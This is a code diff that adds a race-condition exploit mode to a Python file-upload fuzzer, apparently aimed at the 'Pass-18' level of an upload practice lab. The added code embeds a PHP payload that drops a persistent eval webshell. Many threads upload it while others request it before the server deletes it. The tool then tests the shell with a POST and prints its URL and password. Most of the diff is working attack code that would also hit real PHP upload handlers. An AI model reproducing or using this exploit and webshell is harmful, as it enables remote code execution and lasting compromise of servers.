@@ -18,6 +18,14 @@ import sys
 import os
 import argparse
 import time
+import threading
+import queue
+
+try:
+    import requests as req_lib
+except ImportError:
+    print("[错误] 需要安装 'requests' 库，请执行: pip install requests")
+    sys.exit(1)
 
 # Add project root to path
 sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
@@ -100,6 +108,12 @@ def parse_args():
                         help='详细输出模式')
     parser.add_argument('--follow-redirects', action='store_true',
                         help='跟随 HTTP 重定向')
+    parser.add_argument('--race-mode', action='store_true',
+                        help='条件竞争模式（Pass-18）：高频上传并同时访问，利用文件删除前的时间窗口执行代码')
+    parser.add_argument('--race-threads', type=int, default=20,
+                        help='条件竞争模式的并发线程数 (默认: 20)')
+    parser.add_argument('--race-rounds', type=int, default=50,
+                        help='条件竞争模式的上传轮数 (默认: 50)')
 
     return parser.parse_args()
 
@@ -114,6 +128,242 @@ def resolve_input_path(filename, arg_value):
         return input_path
     # Fallback to current directory
     return filename
+
+
+# Race condition webshell content
+RACE_WEBSHELL = "<?php fputs(fopen('shell.php','w'),'<?php @eval($_POST[\"pass\"]) ?>'); ?>"
+
+
+def _run_race_mode(args, headers_clean, body, host, scheme, path, method, payload_template, proxies):
+    """
+    条件竞争模式（Pass-18）
+    
+    原理：服务器先 move_uploaded_file 保存文件，再检查合法性并 unlink 删除。
+    利用多线程高频上传并同时访问上传文件，在文件被删除前触发 PHP 执行，
+    生成持久的 shell.php 文件。
+    """
+    url = '{}://{}{}'.format(scheme, host, path)
+    base_url = '{}://{}'.format(scheme, host)
+    race_success = False
+    race_success_count = 0
+    total_requests = 0
+
+    # Extract boundary and upload part position from body
+    content_type_header = headers_clean.get('Content-Type', headers_clean.get('content-type', ''))
+    boundary = None
+    if 'boundary=' in content_type_header:
+        boundary = content_type_header.split('boundary=')[-1].strip()
+
+    if not boundary:
+        Logger.error("无法从请求中提取 multipart boundary，无法使用条件竞争模式")
+        sys.exit(1)
+
+    from upload_fuzz.http.parser import find_upload_part_in_request
+    upload_start, upload_end, upload_content = find_upload_part_in_request(body, boundary)
+    if upload_start is None:
+        Logger.error("无法在请求中定位上传部分，无法使用条件竞争模式")
+        sys.exit(1)
+
+    # Build the upload filename pattern - use a fixed name for predictability
+    import re
+    filename_match = re.search(r'filename="([^"]+)"', payload_template)
+    if filename_match:
+        original_filename = filename_match.group(1)
+        # Extract base name without extension
+        base_name = original_filename.rsplit('.', 1)[0] if '.' in original_filename else original_filename
+    else:
+        base_name = 'race'
+
+    # Build race payload body
+    race_payload = payload_template
+    # Replace filename with predictable name
+    race_payload = re.sub(r'filename="[^"]*"', 'filename="race.php"', race_payload)
+    # Replace content with race webshell
+    content_pattern = r'(Content-Type:[^\r\n]*\r\n\r\n)(.*?)(?:\r\n--|\Z)'
+    content_match = re.search(content_pattern, race_payload, re.DOTALL)
+    if content_match:
+        content_header = content_match.group(1)
+        race_payload = race_payload[:content_match.start(2)] + RACE_WEBSHELL + race_payload[content_match.end(2):]
+    else:
+        # Fallback: just append webshell
+        race_payload = payload_template.replace('filename="', 'filename="race.php"')
+
+    # Ensure payload line endings
+    race_payload = race_payload.replace('\r\n', '\n').replace('\n', '\r\n')
+    if not race_payload.startswith('\r\n'):
+        race_payload = '\r\n' + race_payload
+    if not race_payload.endswith('\r\n'):
+        race_payload = race_payload + '\r\n'
+
+    full_body = body[:upload_start] + '--' + boundary + race_payload + body[upload_end:]
+
+    # Build headers for upload request (remove Content-Length, let requests compute it)
+    upload_headers = {}
+    for k, v in headers_clean.items():
+        if k.lower() != 'content-length':
+            upload_headers[k] = v
+
+    # Determine the upload directory from the page
+    # Try common paths
+    upload_paths_to_try = ['../upload/race.php', 'upload/race.php', '/upload/race.php']
+
+    # Shared state
+    success_lock = threading.Lock()
+
+    # Queue for access targets (uploaded file path)
+    access_queue = queue.Queue()
+
+    # Counter for total requests
+    counter_lock = threading.Lock()
+
+    def uploader_worker():
+        """线程：高频上传文件"""
+        nonlocal race_success, total_requests
+        while not race_success:
+            try:
+                kwargs = {
+                    'method': method,
+                    'url': url,
+                    'headers': upload_headers,
+                    'data': full_body.encode('utf-8', errors='replace'),
+                    'timeout': args.timeout,
+                    'verify': False,
+                    'allow_redirects': args.follow_redirects,
+                }
+                if proxies:
+                    kwargs['proxies'] = proxies
+
+                resp = req_lib.request(**kwargs)
+                with counter_lock:
+                    total_requests += 1
+
+                # After uploading, immediately try to access the file
+                # The file might be at various paths
+                for upload_path in upload_paths_to_try:
+                    access_queue.put(upload_path)
+
+            except Exception:
+                pass
+
+    def access_worker():
+        """线程：高频访问上传的文件，触发 PHP 执行"""
+        nonlocal race_success, race_success_count, total_requests
+        while not race_success:
+            try:
+                upload_path = access_queue.get(timeout=1)
+            except queue.Empty:
+                continue
+
+            try:
+                # Try to access the uploaded file - this triggers PHP execution
+                file_url = '{}/Pass-18/{}'.format(base_url, upload_path.lstrip('/').replace('../upload/', ''))
+                
+                # Try multiple possible URLs
+                urls_to_try = [
+                    '{}/upload/race.php'.format(base_url),
+                    '{}/Pass-18/upload/race.php'.format(base_url),
+                    '{}/upload/race.php'.format(base_url),
+                    file_url,
+                ]
+                
+                for target_url in urls_to_try:
+                    if race_success:
+                        break
+                    try:
+                        resp = req_lib.get(target_url, timeout=2, verify=False, allow_redirects=False)
+                        with counter_lock:
+                            total_requests += 1
+
+                        # Check if shell.php was created
+                        # If the race webshell executed, it creates shell.php
+                        # We can verify by accessing shell.php
+                        shell_url = target_url.replace('race.php', 'shell.php')
+                        try:
+                            shell_resp = req_lib.get(shell_url, timeout=2, verify=False, allow_redirects=False)
+                            with counter_lock:
+                                total_requests += 1
+
+                            if shell_resp.status_code == 200 and len(shell_resp.content) > 0:
+                                # Verify it's actually a PHP file, not just any 200
+                                # Send a POST to test
+                                test_resp = req_lib.post(shell_url, data={'pass': 'echo "RACE_OK";'},
+                                                       timeout=2, verify=False, allow_redirects=False)
+                                with counter_lock:
+                                    total_requests += 1
+
+                                if 'RACE_OK' in test_resp.text:
+                                    with success_lock:
+                                        if not race_success:
+                                            race_success = True
+                                            race_success_count += 1
+                                            Logger.info("\n[条件竞争成功!] shell.php 已创建: {}".format(shell_url))
+                        except Exception:
+                            pass
+                    except Exception:
+                        pass
+            except Exception:
+                pass
+
+    # Determine upload path from the upload directory
+    # Extract from request path: /Pass-18/index.php -> /Pass-18/
+    upload_dir = path.rsplit('/', 1)[0] if '/' in path else ''
+
+    Logger.info("条件竞争模式（Pass-18）")
+    Logger.info("并发上传线程: {}".format(args.race_threads))
+    Logger.info("总轮数: {}".format(args.race_rounds))
+    Logger.info("WebShell: {}".format(RACE_WEBSHELL))
+    Logger.info("上传文件名: race.php")
+    Logger.info("目标目录: {}".format(upload_dir))
+    Logger.info("开始条件竞争攻击...\n")
+
+    # Start uploader threads
+    upload_threads = []
+    for i in range(args.race_threads):
+        t = threading.Thread(target=uploader_worker, daemon=True)
+        t.start()
+        upload_threads.append(t)
+
+    # Start access threads
+    access_threads = []
+    for i in range(args.race_threads):
+        t = threading.Thread(target=access_worker, daemon=True)
+        t.start()
+        access_threads.append(t)
+
+    # Wait for race to complete or timeout
+    start_time = time.time()
+    max_time = args.race_rounds * 0.5  # Rough estimate
+    last_count = 0
+
+    try:
+        while time.time() - start_time < max_time:
+            time.sleep(1)
+            elapsed = int(time.time() - start_time)
+            with counter_lock:
+                current_total = total_requests
+            rate = current_total / max(elapsed, 1)
+            print('\r  已运行: {}s | 总请求: {} | 速率: {:.0f} req/s'.format(
+                elapsed, current_total, rate), end='')
+            sys.stdout.flush()
+
+            if race_success:
+                print('')
+                Logger.info("条件竞争成功! shell.php 已被创建")
+                break
+    except KeyboardInterrupt:
+        Logger.warn("\n用户中断")
+
+    # Print summary
+    print('')
+    Logger.info("条件竞争测试结束")
+    Logger.info("总请求数: {}".format(total_requests))
+    Logger.info("运行时间: {:.1f}s".format(time.time() - start_time))
+    Logger.info("成功: {}".format(race_success))
+
+    if race_success:
+        Logger.info("shell.php 已被持久化，可通过蚁剑连接: {}/upload/shell.php (密码: pass)".format(base_url))
+    else:
+        Logger.warn("未能触发条件竞争，可尝试增加 --race-threads 或 --race-rounds 参数")
 
 
 def main():
@@ -185,6 +435,15 @@ def main():
     Logger.info("已启用策略 ({}): {}".format(len(enabled_strategies), ', '.join(enabled_strategies)))
     Logger.info("最大 payload 数: {}".format(config.max_payloads))
     Logger.info("WebShell 内容: {}".format('已启用' if config.include_webshell else '已禁用'))
+
+    # Create output directory
+    os.makedirs(OUTPUT_DIR, exist_ok=True)
+
+    # Race mode handling (Pass-18)
+    if args.race_mode:
+        _run_race_mode(args, headers_clean, body, host, scheme, path, method,
+                       payload_template, proxies)
+        return
 
     # Generate payloads
     Logger.info("正在根据模板生成 payload...")
